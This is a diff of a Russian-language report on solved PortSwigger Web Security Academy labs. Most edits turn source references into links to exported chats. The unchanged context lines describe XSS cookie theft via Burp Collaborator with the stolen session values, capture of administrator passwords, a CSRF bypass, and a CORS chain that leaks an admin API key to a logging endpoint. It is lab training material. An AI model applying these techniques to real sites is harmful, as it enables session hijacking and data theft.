-- **Источники:** `report2` (`[p52]`, `[p176]`-`[p178]`), `report1` (`[p402]`-`[p404]`), скриншот `report2/image25.png`, чаты `252c7dc1_parts/part_2.md` (`[339]`-`[351]`), ag_76a7cc57_xss_js_string_and_angular.md, codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md, codex_2026-11-13_01a1d636_xss_6_24_6_25.md.
+- **Источники:** `report2` (`[p52]`, `[p176]`-`[p178]`), `report1` (`[p402]`-`[p404]`), скриншот `report2/image25.png`, чаты `252c7dc1_parts/part_2.md` (`[339]`-`[351]`), [ag_76a7cc57_xss_js_string_and_angular.md](./exported_chats/ag_76a7cc57_xss_js_string_and_angular.md), [codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md](./exported_chats/codex_2026-11-11_01a1cbb6_xss_style_and_6_24.md), [codex_2026-11-13_01a1d636_xss_6_24_6_25.md](./exported_chats/codex_2026-11-13_01a1d636_xss_6_24_6_25.md).
 
 ### 6.25 Выход из песочницы AngularJS и обход CSP (Отражённый XSS, AngularJS и CSP)
 - **Официальное название и сложность:** `Reflected XSS with AngularJS sandbox escape and CSP` (`EXPERT`)
@@ -1218,7 +1219,7 @@
      ```
      (и вариант с `$event.composedPath()` в `part_3.md` `[741]`, `[765]`).
   3. Наблюдаемый результат (`report3_paid/image27.png`): при доставке через Exploit Server выведены cookie и получен статус `LAB Solved`.
-- **Источники:** `report2` (`[p53]`, `[p180]`-`[p182]`), `report1` (`[p406]`-`[p408]`), `report3` (`[p164]`-`[p167]`), `report3_paid` (`[p58]`, `[p173]`-`[p176]`), скриншоты `report2/image26.png`, `report2/image31.png`, `report3_paid/image27.png`, чаты ag_76a7cc57_xss_js_string_and_angular.md, `252c7dc1_parts/part_2.md` (`[343]`-`[355]`), `part_3.md` (`[728]`-`[765]`), codex_2026-11-13_01a1d636_xss_6_24_6_25.md, codex_2026-11-13_01a1d63c_xss_6_25.md (обращение прервалось без вывода решения).
+- **Источники:** `report2` (`[p53]`, `[p180]`-`[p182]`), `report1` (`[p406]`-`[p408]`), `report3` (`[p164]`-`[p167]`), `report3_paid` (`[p58]`, `[p173]`-`[p176]`), скриншоты `report2/image26.png`, `report2/image31.png`, `report3_paid/image27.png`, чаты [ag_76a7cc57_xss_js_string_and_angular.md](./exported_chats/ag_76a7cc57_xss_js_string_and_angular.md), `252c7dc1_parts/part_2.md` (`[343]`-`[355]`), `part_3.md` (`[728]`-`[765]`), [codex_2026-11-13_01a1d636_xss_6_24_6_25.md](./exported_chats/codex_2026-11-13_01a1d636_xss_6_24_6_25.md), [codex_2026-11-13_01a1d63c_xss_6_25.md](./exported_chats/codex_2026-11-13_01a1d63c_xss_6_25.md) (обращение прервалось без вывода решения).
 
 ### 6.26 Использование XSS для кражи cookie (XSS и компрометация cookie)
 - **Официальное название и сложность:** `Exploiting cross-site scripting to steal cookies` (`PRACTITIONER`)
@@ -1239,7 +1240,7 @@
   3. В Burp Collaborator получена строка жертвы (`part_4.md` `[806]` строка 290): `secret=vAGQPljpCyRY0wglf23v20yjIWooLyC5; session=2q1pJLe3UChbRRCwS5fBtaOL9u7zGXiA`.
   4. Через Burp Proxy Intercept в запросе `GET /` собственная cookie `session` заменена на `2q1pJLe3UChbRRCwS5fBtaOL9u7zGXiA`.
   5. Наблюдаемый результат (`report3_paid/image28.png`): баннер `Congratulations, you solved the lab!`.
-- **Источники:** `report1` (`[p410]`-`[p413]`), `report2` (`[p54]`, `[p184]`-`[p187]`), `report3` (`[p169]`-`[p172]`), `report3_paid` (`[p59]`, `[p178]`-`[p181]`), скриншот `report3_paid/image28.png`, чаты `252c7dc1_parts/part_4.md` (`[770]`-`[809]`), ag_76a7cc57_xss_js_string_and_angular.md, ag_ef1df172_xss_cookie_theft.md.
+- **Источники:** `report1` (`[p410]`-`[p413]`), `report2` (`[p54]`, `[p184]`-`[p187]`), `report3` (`[p169]`-`[p172]`), `report3_paid` (`[p59]`, `[p178]`-`[p181]`), скриншот `report3_paid/image28.png`, чаты `252c7dc1_parts/part_4.md` (`[770]`-`[809]`), [ag_76a7cc57_xss_js_string_and_angular.md](./exported_chats/ag_76a7cc57_xss_js_string_and_angular.md), [ag_ef1df172_xss_cookie_theft.md](./exported_chats/ag_ef1df172_xss_cookie_theft.md).
 
 ### 6.27 Использование XSS для перехвата паролей
 - **Официальное название и сложность:** `Exploiting cross-site scripting to capture passwords` (`PRACTITIONER`)
@@ -1271,7 +1272,7 @@
      ```
   3. После обновления страницы блога учетные данные администратора прочитаны из опубликованного комментария и использованы для входа.
   4. Наблюдаемый результат (`report2/image27.png`, `report1/image84.png`): баннер `LAB Solved`.
-- **Источники:** `report2` (`[p55]`, `[p189]`-`[p191]`), `report1` (`[p415]`-`[p417]`), скриншот `report2/image27.png`, чаты `252c7dc1_parts/part_2.md` (`[357]`-`[361]`), ag_76a7cc57_xss_js_string_and_angular.md.
+- **Источники:** `report2` (`[p55]`, `[p189]`-`[p191]`), `report1` (`[p415]`-`[p417]`), скриншот `report2/image27.png`, чаты `252c7dc1_parts/part_2.md` (`[357]`-`[361]`), [ag_76a7cc57_xss_js_string_and_angular.md](./exported_chats/ag_76a7cc57_xss_js_string_and_angular.md).
 
 ### 6.28 Использование XSS для обхода защиты от CSRF
 - **Официальное название и сложность:** `Exploiting XSS to bypass CSRF defenses` (`PRACTITIONER`)
@@ -1298,7 +1299,7 @@
      ```
      (Примечание: в чате `ag_76a7cc57` строка отчета была сгенерирована под временным номером `6.27`, в отчетах `report1` и `report2` корректно идет под `6.28`).
   4. Наблюдаемый результат (`report2/image28.png`, `report1/image85.png`): баннер `LAB Solved`.
-- **Источники:** `report2` (`[p56]`, `[p192]`-`[p194]`), `report1` (`[p418]`-`[p420]`), скриншот `report2/image28.png`, чат ag_76a7cc57_xss_js_string_and_angular.md (`[795]`-`[915]`).
+- **Источники:** `report2` (`[p56]`, `[p192]`-`[p194]`), `report1` (`[p418]`-`[p420]`), скриншот `report2/image28.png`, чат [ag_76a7cc57_xss_js_string_and_angular.md](./exported_chats/ag_76a7cc57_xss_js_string_and_angular.md) (`[795]`-`[915]`).
 
 ### 6.29 Отражённый XSS со строгой CSP и незавершённой разметкой
 - **Официальное название и сложность:** `Reflected XSS protected by very strict CSP, with dangling markup attack` (`PRACTITIONER`)
@@ -1352,7 +1353,7 @@
 В ходе анализа выявлены смежные лабораторные работы из последующих блоков, опирающиеся на техники Блока 6 (XSS и инъекции в браузере):
 - **7.5 / 7.6 (CSRF с cookie в подконтрольном параметре):** используют инъекцию перевода строки в параметре поиска для подстановки cookie жертве (подробный разбор в секции Блоков 7-11).
 - **7.9 (`SameSite Strict bypass via sibling domain`):** использует отраженный XSS в форме входа на родственном поддомене `cms-...` для перехвата истории чата по WebSocket и отправки данных в Collaborator (закрыта в `report3_paid/image29.png`).
-- **8.3 (`CORS vulnerability with trusted insecure protocols`):** использует отраженный XSS в параметре `productId` на незащищенном поддомене `http://stock.<lab-id>.web-security-academy.net/?productId=4<script>...</script>&storeId=1` для чтения `/accountDetails` с `withCredentials=true`. При дорешивании 2026-12-06 (`part_4.md`, ag_85df8745_lab_8_3_report.md, `report3_paid/image32.png`) для обхода принудительного HTTPS-First в Chrome 158 применена связка `window.open` + `Cache-Control: no-store` + перезапись `/exploit` в `302 Found` + `history.back()`.
+- **8.3 (`CORS vulnerability with trusted insecure protocols`):** использует отраженный XSS в параметре `productId` на незащищенном поддомене `http://stock.<lab-id>.web-security-academy.net/?productId=4<script>...</script>&storeId=1` для чтения `/accountDetails` с `withCredentials=true`. При дорешивании 2026-12-06 (`part_4.md`, [ag_85df8745_lab_8_3_report.md](./exported_chats/ag_85df8745_lab_8_3_report.md), `report3_paid/image32.png`) для обхода принудительного HTTPS-First в Chrome 158 применена связка `window.open` + `Cache-Control: no-store` + перезапись `/exploit` в `302 Found` + `history.back()`.
 
 
 ---
@@ -1700,7 +1701,7 @@ if (!window.opener && location.search === '') {
 ```
   - Наблюдаемый результат: при `history.back()` браузер Chrome 158 жертвы получил `302 Found` и загрузил `http://stock...` по чистому HTTP, XSS выполнил запрос к `/accountDetails` и слил API-ключ администратора в `/log?key=...`. Статус `LAB Solved` подтвержден на `report3_paid/image32.png` и локальном скрине `Screenshot 2026-12-07 013448.png`.
   - *Примечание из `ag_85df8745`*: в конец файла `ЮнусовАВ_report3.docx` при верстке попал посторонний технический текст про запуск `Hermes` и `docker start`, при этом в `report3_paid/image33.png` отображен финальный прогресс 39% (35/64 Apprentice, 66/175 Practitioner, 8/40 Expert = 109).
-- **Источники**: `ЮнусовАВ_report2.docx` (`[p258-p260]`), `report2/image44.png`, `report2/image45.png`, `ЮнусовАВ_report3.docx` (`[p192-p194]`), `ЮнусовАВ_report3_с_платными.docx` (`[p63, p201-p203]`), `report3_paid/image32.png`, `Screenshot 2026-12-07 013448.png`, `ag_85df8745_lab_8_3_report.md`, `ag_c5746126_cors_xss_debug.md`, `codex_2026-12-06_01a24c69_cors_8_3.md`, `codex_2026-12-06_01a24c6e_cors_daybreak.md`, `codex_2026-12-06_01a24c6e_cors_daybreak2.md`, `scratch/252c7dc1_parts/part_2.md` (`lines 3186-3479`), `scratch/252c7dc1_parts/part_4.md` (`lines 1703-3672`).
+- **Источники**: `ЮнусовАВ_report2.docx` (`[p258-p260]`), `report2/image44.png`, `report2/image45.png`, `ЮнусовАВ_report3.docx` (`[p192-p194]`), `ЮнусовАВ_report3_с_платными.docx` (`[p63, p201-p203]`), `report3_paid/image32.png`, `Screenshot 2026-12-07 013448.png`, `exported_chats/ag_85df8745_lab_8_3_report.md`, `exported_chats/ag_c5746126_cors_xss_debug.md`, `exported_chats/codex_2026-12-06_01a24c69_cors_8_3.md`, `exported_chats/codex_2026-12-06_01a24c6e_cors_daybreak.md`, `exported_chats/codex_2026-12-06_01a24c6e_cors_daybreak2.md`, `scratch/252c7dc1_parts/part_2.md` (`lines 3186-3479`), `scratch/252c7dc1_parts/part_4.md` (`lines 1703-3672`).
 
 ---
 
